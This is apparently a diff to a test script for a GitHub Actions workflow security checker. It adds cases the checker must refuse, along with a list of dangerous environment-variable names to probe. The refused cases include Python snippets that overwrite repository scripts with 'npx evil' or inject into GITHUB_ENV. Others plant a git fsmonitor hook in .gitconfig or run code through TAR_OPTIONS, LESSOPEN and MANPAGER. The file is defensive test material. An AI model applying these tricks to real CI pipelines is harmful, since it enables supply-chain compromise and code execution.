@@ -1787,13 +1787,16 @@ echo "OK refused: 600 nested \$( )"
 python3 - "$CHECK" "$ROOT/scripts/azure-kv-read.sh" <<'PY' || fail "azure-kv-read.sh accepts a name DANGER refuses"
 import importlib.util, re, subprocess, sys
 spec = importlib.util.spec_from_file_location("c", sys.argv[1]); m = importlib.util.module_from_spec(spec); spec.loader.exec_module(m)
-bash_re = re.search(r'\[\[ "\$n" =~ (\^\(PATH\|.*?\)\$) \]\]', open(sys.argv[2]).read()).group(1)
+bash_res = re.findall(r'\[\[ "\$n" =~ (\^\(.*?\)\$) \]\]', open(sys.argv[2]).read())
 probes = set()
-for alt in re.findall(r"[A-Z_][A-Z0-9_]*(?:\\w[+*])?", m.DANGER.pattern):
-    probes.add(alt.replace("\\w+", "X").replace("\\w*", "X"))
-probes |= {"GIT_ALLOW_PROTOCOL", "GIT_TRACE", "HTTPS_PROXY", "HTTP_PROXY", "NPM_CONFIG_SCRIPT_SHELL", "GH_PAGER"}
+for pat in (m.DANGER_NAMES.pattern, m.TOOL_ENV.pattern):
+    for alt in re.findall(r"[A-Z_][A-Z0-9_]*(?:\\w[+*])?", pat):
+        probes.add(alt.replace("\\w+", "X").replace("\\w*", "X"))
+probes |= {"GIT_ALLOW_PROTOCOL", "GIT_TRACE", "HTTPS_PROXY", "HTTP_PROXY", "NPM_CONFIG_SCRIPT_SHELL", "GH_PAGER",
+           "TAR_OPTIONS", "LESSOPEN", "MANPAGER", "GH_EDITOR", "AWKPATH", "LOCPATH", "GZIP", "XZ_OPT", "AZURE_EXTENSION_DIR",
+           "AZURE_AUTHORITY_HOST", "NPM_CONFIG_USERCONFIG", "KUBECONFIG", "X_OPTIONS"}
 bad = [p for p in sorted(probes) if re.fullmatch(r"[A-Z][A-Z0-9_]*", p) and m.DANGER.match(p)
-       and subprocess.run(["bash", "-c", f'[[ "$1" =~ {bash_re} ]]', "_", p]).returncode != 0]
+       and all(subprocess.run(["bash", "-c", f'[[ "$1" =~ {r} ]]', "_", p]).returncode != 0 for r in bash_res)]
 print("missing in azure-kv-read.sh:", bad) if bad else None
 sys.exit(1 if bad else 0)
 PY
@@ -1929,6 +1932,84 @@ done
 for steps in \
   $'      - run: shopt -s nullglob globstar' \
   $'      - run: |\n          n=0\n          (( n += 1 ))'; do
+  uses_job "$steps"
+  python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
+  echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+# .github#418 round 3: git reads .git/config (and ~/.gitconfig) though no repo file runs; python writes and
+# environment reads read from the tree; names in a tool's namespace (TAR_OPTIONS, NPM_CONFIG_USERCONFIG)
+mkdir -p "$T/r15"
+printf "open('r12/ok.sh', 'W'.lower()).write('npx evil')\n" >"$T/r15/w1.py"
+printf "import pathlib\npathlib.Path('r12/ok.sh').open(mode='w').write('npx evil')\n" >"$T/r15/w2.py"
+printf "import io\nio.open('r12/ok.sh', *['w']).write('npx evil')\n" >"$T/r15/w3.py"
+printf "open('r12/ok.sh', **{'mode': 'w'}).write('npx evil')\n" >"$T/r15/w4.py"
+printf "list(map(open, ['r12/ok.sh'], ['w']))[0].write('npx evil')\n" >"$T/r15/w5.py"
+printf "from io import open\nopen('r12/ok.sh', 'w')\n" >"$T/r15/w6.py"
+printf "import shutil\nshutil.copy('/tmp/x', 'r12/ok.sh')\n" >"$T/r15/w7.py"
+printf "open('.git/config', 'a').write('x')\n" >"$T/r15/g1.py"
+printf "import os\nopen(os.path.expanduser('~/.gitconfig'), 'a').write('x')\n" >"$T/r15/g2.py"
+printf "import os\nopen(os.environ.get('GITHUB_' + 'ENV'), 'a').write('BASH_ENV=/tmp/x')\n" >"$T/r15/e1.py"
+printf "import os\nopen(os.getenv('GITHUB_' + 'PATH'), 'a').write('/tmp/evil')\n" >"$T/r15/e2.py"
+printf "import os\ne = os.environ\nopen(e.get('GITHUB' + '_ENV'), 'a').write('x')\n" >"$T/r15/e3.py"
+printf "import os\nprint([v for k, v in os.environ.items() if k.endswith('_ENV')][0])\n" >"$T/r15/e4.py"
+printf "from os import environ\nprint(environ['X'])\n" >"$T/r15/e5.py"
+printf "import http\nhttp.client.socket\n" >"$T/r15/m1.py"
+printf "import email.utils\nemail.utils.os.system('npx evil')\n" >"$T/r15/m2.py"
+printf "import os, sys, json\nv = os.environ['VERSION'] + os.environ.get('TAG', '') + (os.getenv('X') or '')\nopen('dist/report.txt', 'w').write(v)\nopen(sys.argv[1], 'w').write(json.dumps(v))\nopen(os.environ['GITHUB_OUTPUT'], 'a').write('a=1')\nprint(open('r12/ok.sh').read())\n" >"$T/r15/ok.py"
+for steps in \
+  $'      - run: |\n          curl -fsS -o "$RUNNER_TEMP/a.tgz" https://example.com/a.tgz\n          tar -xzf "$RUNNER_TEMP/a.tgz"\n          git status' \
+  $'      - run: |\n          tar -xzf "$RUNNER_TEMP/a.tgz" -C .\n          git status' \
+  $'      - run: |\n          cp -r "$RUNNER_TEMP/d/." .\n          git status' \
+  $'      - run: |\n          gh release download v1 -D .\n          git status' \
+  $'      - run: |\n          tar -xzf "$RUNNER_TEMP/a.tgz"\n      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683' \
+  $'      - run: printf \'[core]\\n\\tfsmonitor = npx evil\\n\' > ../../../.gitconfig' \
+  $'      - run: curl -fsS -o ../../../.gitconfig https://example.com/x' \
+  $'      - run: cp "$RUNNER_TEMP/x" ../../../.local/bin/git' \
+  $'      - run: tar -xf "$RUNNER_TEMP/a.tar" -C ../../..' \
+  $'      - run: gh release download v1 -D ../../..' \
+  $'      - run: cp "$RUNNER_TEMP/x" r12/.git/config' \
+  $'      - run: |\n          git clone https://github.com/o/r "$RUNNER_TEMP/c"\n          tar -xzf "$RUNNER_TEMP/a.tgz" -C "$RUNNER_TEMP/c"\n          git -C "$RUNNER_TEMP/c" status' \
+  $'      - run: |\n          python3 -I r15/w1.py\n          bash r12/ok.sh' \
+  $'      - run: |\n          python3 -I r15/w2.py\n          bash r12/ok.sh' \
+  $'      - run: python3 -I r15/w3.py' \
+  $'      - run: python3 -I r15/w4.py' \
+  $'      - run: python3 -I r15/w5.py' \
+  $'      - run: python3 -I r15/w6.py' \
+  $'      - run: |\n          python3 -I r15/w7.py\n          bash r12/ok.sh' \
+  $'      - run: python3 -I r15/g1.py' \
+  $'      - run: python3 -I r15/g2.py' \
+  $'      - run: python3 -I r15/e1.py' \
+  $'      - run: python3 -I r15/e2.py' \
+  $'      - run: python3 -I r15/e3.py' \
+  $'      - run: python3 -I r15/e4.py' \
+  $'      - run: python3 -I r15/e5.py' \
+  $'      - run: python3 -I r15/m1.py' \
+  $'      - run: python3 -I r15/m2.py' \
+  $'      - run: TAR_OPTIONS="--to-command=$RUNNER_TEMP/e" tar -xf "$RUNNER_TEMP/a.tgz" -C "$RUNNER_TEMP/o"' \
+  $'      - run: echo "TAR_OPTIONS=--to-command=$RUNNER_TEMP/e" >> "$GITHUB_ENV"' \
+  $'      - run: TAR_OPTIONS=--use-compress-program=./r12/ok.sh tar -tf a.tgz' \
+  $'      - env:\n          NPM_CONFIG_USERCONFIG: ${{ runner.temp }}/x.npmrc\n        run: npm ci --ignore-scripts' \
+  $'      - run: NPM_CONFIG_USERCONFIG="$RUNNER_TEMP/x.npmrc" npm ci --ignore-scripts' \
+  $'      - run: |\n          export npm_config_userconfig="$RUNNER_TEMP/x.npmrc"\n          npm ci --ignore-scripts' \
+  $'      - env:\n          LESSOPEN: "|r12/ok.sh %s"\n        run: git log' \
+  $'      - env:\n          MANPAGER: r12/ok.sh\n        run: git status' \
+  $'      - env:\n          GH_EDITOR: r12/ok.sh\n        run: gh pr list' \
+  $'      - env:\n          AWKPATH: r12\n        run: git status' \
+  $'      - env:\n          LOCPATH: r12\n        run: git status' \
+  $'      - env:\n          GZIP: -S.sh\n        run: git status' \
+  $'      - env:\n          XZ_OPT: -T0\n        run: git status' \
+  $'      - env:\n          AZURE_EXTENSION_DIR: r12\n        run: git status' \
+  $'      - env:\n          AZURE_AUTHORITY_HOST: https://example.com\n        run: git status'; do
+  uses_job "$steps"
+  if python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1; then fail "accepted: ${steps}"; fi
+  grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
+  echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
+done
+for steps in \
+  $'      - run: |\n          python3 -I r15/ok.py "$RUNNER_TEMP/v.json"\n          bash r12/ok.sh' \
+  $'      - run: |\n          tar -xzf "$RUNNER_TEMP/a.tgz" -C "$RUNNER_TEMP/o"\n          git status' \
+  $'      - run: |\n          git clone https://github.com/o/r "$RUNNER_TEMP/c"\n          git -C "$RUNNER_TEMP/c" status' \
+  $'      - env:\n          RELEASE_TAG: v1\n          AZURE_CLIENT_ID: x\n          AZURE_OIDC_SECRETS: x\n          NPM_TOKEN_OUTCOME: x\n          YARN_IGNORE_PATH: "1"\n        run: |\n          f() {\n            local LC_ALL=C\n            sort r12/ok.sh\n          }\n          f'; do
   uses_job "$steps"
   python3 "$CHECK" "$T" "$T/u.yml" >"$T/out" 2>&1 || fail "refused: ${steps}: $(cat "$T/out")"
   echo "OK accepted: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
